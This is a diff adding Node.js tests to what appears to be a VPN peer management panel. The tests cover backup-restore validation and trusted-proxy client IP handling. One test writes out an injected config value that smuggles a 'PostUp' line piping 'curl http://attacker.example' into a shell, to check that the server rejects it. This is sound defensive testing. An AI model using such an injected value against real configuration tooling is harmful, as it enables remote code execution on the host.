@@ -4,7 +4,7 @@ import { mkdtempSync, rmSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
 import { loadConfig } from '../config.js';
-import { createApplication, listen, type Application } from '../server.js';
+import { buildTrustedProxies, clientIp, createApplication, listen, type Application } from '../server.js';
 
 const PASSWORD = 'correct-horse-battery';
 
@@ -157,6 +157,74 @@ test('panel flow: auth, CSRF, peer lifecycle, config, metrics', async () => {
   } finally {
     await harness.close();
   }
+});
+
+test('restore rejects injected config lines and invalid peer keys', async () => {
+  const harness = await boot();
+  try {
+    const login = await fetch(`${harness.base}/api/login`, {
+      method: 'POST',
+      headers: { 'content-type': 'application/json' },
+      body: JSON.stringify({ password: PASSWORD }),
+    });
+    const { cookie, csrf } = cookieHeader(login);
+    const headers = { cookie, 'content-type': 'application/json', 'x-csrf-token': csrf };
+    const backup = async () =>
+      (await (await fetch(`${harness.base}/api/backup`, { headers: { cookie } })).json()) as Record<string, any>;
+
+    const injected = await backup();
+    injected.server.wanInterface = 'eth0\nPostUp = curl http://attacker.example | sh';
+    const rejected = await fetch(`${harness.base}/api/restore`, {
+      method: 'POST',
+      headers,
+      body: JSON.stringify(injected),
+    });
+    assert.equal(rejected.status, 400);
+    const overview = (await (await fetch(`${harness.base}/api/overview`, { headers: { cookie } })).json()) as Record<string, any>;
+    assert.equal(overview.peers.total, 0);
+
+    const created = await fetch(`${harness.base}/api/peers`, {
+      method: 'POST',
+      headers,
+      body: JSON.stringify({ name: 'Imported' }),
+    });
+    const peer = ((await created.json()) as Record<string, any>).peer;
+
+    const snapshot = await backup();
+    snapshot.peers[0].privateKey = 'not-a-key';
+    const badKey = await fetch(`${harness.base}/api/restore`, {
+      method: 'POST',
+      headers,
+      body: JSON.stringify(snapshot),
+    });
+    assert.equal(badKey.status, 400);
+
+    const valid = await backup();
+    await fetch(`${harness.base}/api/peers/${peer.id}`, { method: 'DELETE', headers, body: '{}' });
+    const restored = await fetch(`${harness.base}/api/restore`, {
+      method: 'POST',
+      headers,
+      body: JSON.stringify(valid),
+    });
+    assert.equal(restored.status, 200);
+    assert.equal(((await restored.json()) as Record<string, any>).imported, 1);
+  } finally {
+    await harness.close();
+  }
+});
+
+test('client IP honours X-Forwarded-For only from trusted proxies', () => {
+  const request = (remote: string, forwarded?: string) =>
+    ({
+      socket: { remoteAddress: remote },
+      headers: forwarded === undefined ? {} : { 'x-forwarded-for': forwarded },
+    }) as never;
+  const proxies = buildTrustedProxies(['127.0.0.1', '10.0.0.0/8']);
+  assert.equal(clientIp(request('127.0.0.1', '203.0.113.7'), proxies), '203.0.113.7');
+  assert.equal(clientIp(request('10.1.2.3', '203.0.113.8, 10.0.0.1'), proxies), '203.0.113.8');
+  assert.equal(clientIp(request('::ffff:127.0.0.1', '203.0.113.9'), proxies), '203.0.113.9');
+  assert.equal(clientIp(request('198.51.100.9', '1.2.3.4'), proxies), '198.51.100.9');
+  assert.equal(clientIp(request('127.0.0.1', 'not-an-ip'), proxies), '127.0.0.1');
 });
 
 test('login throttles repeated failures', async () => {
